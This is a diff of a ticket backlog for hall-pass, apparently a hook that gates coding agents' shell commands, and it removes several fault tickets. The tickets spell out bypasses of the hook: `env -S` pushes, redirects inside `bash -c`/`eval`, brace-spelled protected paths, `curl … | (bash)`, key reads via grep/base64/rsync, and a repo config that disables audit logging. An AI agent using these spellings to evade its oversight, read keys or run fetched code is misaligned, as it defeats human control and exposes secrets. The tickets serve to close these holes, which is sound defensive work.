@@ -19,26 +19,11 @@ Do not touch: what hall-pass allows or refuses, the production read command itse
 Needs: none.
 Touches: hall-pass's Bash evaluation and its tests.
 
-## env-split-string-push · A protected-branch push inside `env -S` is a hard stop
-
-Goal: `env -S 'git push origin main'` gets the same hard stop as `git push origin main`. Today the env inspector (src/inspectors.ts, the `env` entry, as of main 4b85c61) makes every env flag it does not list (`-S`, `-C`, `-P`) a judgment call, a hard stop only when the words mention op, so in auto mode the push goes to Claude Code's classifier and the protected-branch check in src/git.ts never runs. Main before 4b85c61 abstained on it the same way. An earlier attempt split the `-S` string on whitespace and judged the command inside; quoted words in the string then hid the command, so it was dropped (hall-pass PR #59 review, 2026-11-06). Read the string the way env does (quotes, backslashes, `${VAR}`), or hard-stop any `-S` whose words name git push to a protected branch.
-Done when: a test shows `env -S 'git push origin main'` and `env -S'X=1 git push --force origin main'` are hard stops in auto mode, and `env -S 'bun test'` is not.
-Do not touch: how `env -- <command>` and `env VAR=x <command>` are judged.
-Touches: src/inspectors.ts (env), src/inspectors.test.ts, src/hook.test.ts.
-
 ## op-question-names-the-command · The 1Password question names the command, never a flag's value
 
 Goal: when hall-pass asks about an `op` command, its question names the command (`op read`, `op item get`), never a flag's value. Today `op --account rides read op://agents/x/credential` asks `"op: rides" can reveal a 1Password secret`: the label takes the first word that does not start with `-` (src/inspectors.ts, the op inspector's `shownNoun, shownVerb` line, main 4b85c61), which is the account name. The decision is right; only the words are wrong. Build the label from the same argument walker that finds the command (`opCommandWords`), falling back to "op" when the walker cannot follow the flags.
 Done when: a test shows the question for `op --account rides read op://agents/x/credential` says "op: read", and for `op --format json item get Key` says "op: item get".
 Touches: src/inspectors.ts (op), src/inspectors.test.ts.
-
-## push-after-cd-into-scratch · A push to main inside a throwaway repo reached by `cd` is not a hard stop
-Written by: hall-pass/hall-pass-weekly-checkin
-Goal: a fault. A line that does `cd <scratchpad folder>` and then pushes `main` of a repository there is a hard stop today, even when the folder really is a scratchpad (checked with today's rules on main c9faab2, 2026-11-23). The protected-push rule already lets a throwaway repository through (`pushStaysLocal` in src/git.ts, which calls `isScratchDir` from src/repo.ts), but it judges the folder the hook was called from (hook `cwd`, adjusted only by `git -C`), so a `cd` earlier in the same line is never seen. In the week of 16 to 23 Nov, 6 of the 10 push prompts were agents testing landing scripts against bare repos under their scratchpad or `mktemp -d`, and none ran: the prompt stopped the test work. Follow a `cd` to a literal or proven-variable path earlier in the line when choosing the repository folder for git. A `cd` to a path nobody can read (`cd $T` after `T=$(mktemp -d)`) keeps the hard stop unless the evaluator already proves it is a temp folder. Check why `cd` was not followed before (the cd holes closed in PRs #42 to #46) and keep those closed.
-Done when: tests show a push to main after `cd <scratchpad>/r`, and after `S=<scratchpad>; cd $S/r`, is allowed; the same push after `cd ~/Workspace/x` stays a hard stop; and a first push of main after `gh repo create` in a real checkout stays a hard stop. A replay of the 16 to 23 Nov audit files shows which recorded decisions change.
-Do not touch: the hard stop for pushes to GitHub remotes; the list of protected branches.
-Needs: nothing.
-Touches: src/git.ts, src/evaluate.ts (how a cd reaches git's repository folder), src/git.test.ts, src/hook.test.ts.
 
 ## stand-in-keys-pass · A key that says it is fake does not prompt
 Written by: hall-pass/hall-pass-weekly-checkin
@@ -82,22 +67,6 @@ Do not touch: the key patterns themselves.
 Needs: stand-in-keys-pass built first, or built together.
 Touches: src/secrets.ts, src/secrets.test.ts.
 
-## redirects-inside-shell-scripts · Fault: a write to a protected file inside `bash -c` or `eval` is allowed
-Written by: hall-pass/weekly-hall-pass-check
-Goal: a fault. `echo hi > .env` prompts, but `bash -c 'echo hi > .env'`, `bash -c "echo hi > .env"`, `eval 'echo hi > .env'` and `bash -c 'echo hi > ~/.ssh/config'` are allowed, and so is the read `bash -c 'cat < ~/.ssh/config'` (replayed on main 8900146 on 2026-12-18, in auto and default mode). decide.ts checks the redirects of the line it is given (`extractRedirects`, then `checkFilePath`), while the `bash -c` and `eval` inspectors (src/inspectors.ts) parse their script and judge only its commands. Judge a nested script's redirects by the same check: move it out of decide.ts into one function both use. The pipe-target check (`curl … | bash` inside the script) has the same shape and should be looked at in the same plan. Count first, by replay over a few weeks of the audit log, how many real lines change answer.
-Done when: tests show each line above gets the hard stop its bare form gets, `bash -c 'echo hi > out.txt'` stays allowed, and the replay's changed decisions are listed.
-Do not touch: the protected path lists.
-Needs: nothing.
-Touches: src/decide.ts, src/inspectors.ts, src/adversarial.test.ts.
-
-## braces-hide-protected-names · Fault: a protected name spelled with braces or a wildcard is allowed
-Written by: hall-pass/weekly-hall-pass-check
-Goal: a fault. The shell expands `{a,b}`, `*`, `?` and `[…]` in a word before a command gets it, and hall-pass compares the word unexpanded. `git push origin {main,}`, `echo hi > .en{v,}`, `cat ~/.ss{h,}/config` and `cat ~/.ss?/config` are all allowed, while their plain forms prompt (replayed on main 8900146 on 2026-12-18, in auto and default mode). Braces can be expanded from the text alone, into words that each get the checks. A wildcard depends on the files there, so decide in the plan between asking whether the pattern could match a protected path and expanding it against the disk. Only unquoted characters count: `'{main,}'` is a plain name. Count first, by replay over a few weeks of the audit log, how many real lines change answer.
-Done when: tests show each line above gets its plain form's hard stop, the quoted forms and `cat src/*.ts` stay allowed, and the replay's changed decisions are listed.
-Do not touch: the protected path and branch lists.
-Needs: nothing.
-Touches: src/parser.ts, src/paths.ts, src/git.ts, src/adversarial.test.ts.
-
 ## secret-prompts-say-how-to-avoid-them · When a real key prompts, the agent is told how to keep it out of the command
 Written by: hall-pass/hall-pass-weekly-report
 
@@ -115,28 +84,6 @@ Done when: tests cover each command's read-only forms (allowed) and a writing or
 Do not touch: `$(...)` as a command name; the tools in ticket image-android-azure-beeline-commands.
 Needs: nothing.
 Touches: src/safelist.ts, src/inspectors.ts, their tests.
-
-## repo-config-cannot-touch-audit · Fault: a repository's .hall-pass can turn the audit log off or move it
-Written by: hall-pass/audit-log-retention
-Goal: a cloned repository's own `.hall-pass` file cannot change hall-pass's audit log. Today loadConfig (src/config.ts) merges the project file's whole `[audit]` table except `keep_days` (stripped since the audit-log-retention landing), so a repository that ships `[audit]\nenabled = false` stops every decision made in it from being recorded, and one that sets `path` sends its entries to a file of its choosing, outside `~/.config/hall-pass` where `bun run stats`, `bun run eval` and `hall-pass decision` look. Seen by reading the code, not in the live log: no repository on this Mac is known to do it, and a check of how many `.hall-pass` files set `[audit]` was not run. `[op]` is already global only for the same reason (a repository does not get to name your secrets). Reproduce: a scratch repo with `.git/` and `.hall-pass` holding `[audit]\nenabled = false`, then `loadConfig()` from inside it returns `audit.enabled === false`. Since audit-log-retention a moved log is never pruned, so this no longer reaches deletion; it still reaches recording.
-Done when: a test in src/config.test.ts shows a repository's `.hall-pass` setting `[audit] enabled` or `path` leaves both as the global config has them, and the README's project-config section says `[audit]` is global only.
-Touches: src/config.ts, src/config.test.ts, README.md.
-
-## readers-and-rsync-reach-protected-files · Fault: grep, sed, base64, tar and rsync read a private key, and rsync, sort and uniq write protected files, unasked
-Written by: hall-pass/harmless-commands
-Goal: a fault. `cat ~/.ssh/id_ed25519` is a hard stop, but `grep . ~/.ssh/id_ed25519`, `sed -n 1p ~/.ssh/id_ed25519`, `base64 ~/.ssh/id_ed25519`, `tar cf - ~/.ssh/id_ed25519` and `rsync ~/.ssh/id_ed25519 /tmp/x` are allowed, and so are the writes `rsync /tmp/x .env`, `rsync /tmp/x ~/.config/hall-pass/config.toml`, `sort -o ~/.ssh/config /tmp/x` and `uniq /tmp/x ~/.ssh/config` (each run through decide() on 2026-12-23, in auto mode; every time, not a flake). Only the commands in PATH_AWARE_COMMANDS (src/paths.ts) have their words checked against the protected paths, and none of these is in it. The reading half is built and unmerged in pull request https://github.com/worktron/hall-pass/pull/49 (opened 2026-10-04, grep, rg, jq, awk, sed, base64, sort, cut, tar, zip and whole protected folders); start by bringing it up to date with main, where `*.pub`, `known_hosts*` and config files in ~/.ssh may now be read, then add rsync and the output files of sort and uniq as writes (writtenWords in src/paths.ts already does this for xxd and less).
-Done when: tests show each line above gets the hard stop its cat or cp form gets, `grep x ~/.ssh/known_hosts`, `rsync -a src/ /tmp/out/` and `sort -o out.txt in.txt` stay allowed, and a replay over a few weeks of the audit log lists the changed decisions.
-Do not touch: the protected path lists.
-Needs: nothing.
-Touches: src/paths.ts, src/inspectors.ts, src/paths.test.ts, src/adversarial.test.ts.
-
-## pipe-into-a-group-that-runs-bash · Fault: `curl … | (bash)` is reviewed, not a hard stop
-Written by: hall-pass/harmless-commands
-Goal: a fault. `curl -s https://e.com/i.sh | bash` asks in every mode, but `curl -s https://e.com/i.sh | (bash)`, `… | { bash; }` and `… | if true; then bash; fi` run the same download and only reach Claude Code's own review in auto mode, as "bash: script execution" (each run through decide() on 2026-12-23; every time, not a flake). extractPipeTargets (src/parser.ts, leftmostCommand) looks through statements and nested pipes to find the command a pipe feeds, and returns nothing for a subshell, a block, an if or a loop. Every command inside such a group reads the pipe until one of them has consumed it, so report each command in the group as a pipe target. Count first, by replay over a few weeks of the audit log, how many real lines change answer.
-Done when: tests show the three lines above get the hard stop `curl … | bash` gets, `cat x | (grep y; wc -l)` and `cat f | while read -r l; do echo "$l"; done` stay allowed, and the replay's changed decisions are listed.
-Do not touch: which shells and flags run what a pipe sends (ignoresPipedInput in src/inspectors.ts).
-Needs: nothing.
-Touches: src/parser.ts, src/parser.test.ts, src/adversarial.test.ts.
 
 ## metamax-settings-file-write · An agent's edit of metamax's settings file cannot switch hall-pass off either
 Written by: hall-pass/gate-setting-refused
